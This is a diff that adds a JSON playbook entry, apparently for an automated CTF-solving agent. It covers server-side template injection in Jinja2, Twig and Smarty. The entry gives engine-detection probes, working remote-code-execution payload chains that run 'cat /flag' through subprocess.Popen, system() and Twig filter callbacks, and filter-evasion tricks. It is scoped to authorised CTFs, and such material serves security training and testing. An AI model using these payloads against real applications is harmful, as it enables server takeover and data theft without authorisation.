@@ -1,0 +1,27 @@
+{
+  "id": "web-ssti-rce",
+  "title": "SSTI：模板注入识别与 RCE（jinja2/twig/smarty）",
+  "category": "web-command-injection",
+  "tags": ["web", "ssti", "模板注入", "jinja2", "twig", "smarty", "{{", "{%", "template"],
+  "triggers": [
+    "ssti",
+    "模板注入",
+    "jinja2",
+    "twig",
+    "smarty",
+    "{{.*}}",
+    "template.*injection"
+  ],
+  "skill": "command-template-injection",
+  "budget": 5,
+  "playbook": [
+    "识别引擎：发 `{{7*7}}`/`${7*7}`/`#{7*7}` 看回显 49 确定模板引擎",
+    "jinja2 RCE：`{{config}}`、`{{''.__class__.__mro__[1].__subclasses__()}}` 找 `subprocess.Popen`，`{{().__class__.__bases__[0].__subclasses__()[<idx>]('cat /flag',shell=True)}}`",
+    "twig/smarty：`{{_self.env.registerUndefinedFilterCallback('system')}}{{_self.env.getFilter('cat /flag')}}`、`{system('cat /flag')}`",
+    "过滤时：下划线用 `\u005f`、点用 `['attr']`、`__getattribute__`、`|attr`",
+    "先确认是回显型（直接看输出）还是盲注（延时/外带）"
+  ],
+  "lesson": "SSTI 先发 `{{7*7}}` 确认引擎，再按引擎各自的魔术链 RCE；过滤时换属性访问写法。",
+  "applicability": "授权 CTF 中输入进入服务端模板渲染、表达式求值的 SSTI/模板注入场景。",
+  "status": "curated"
+}
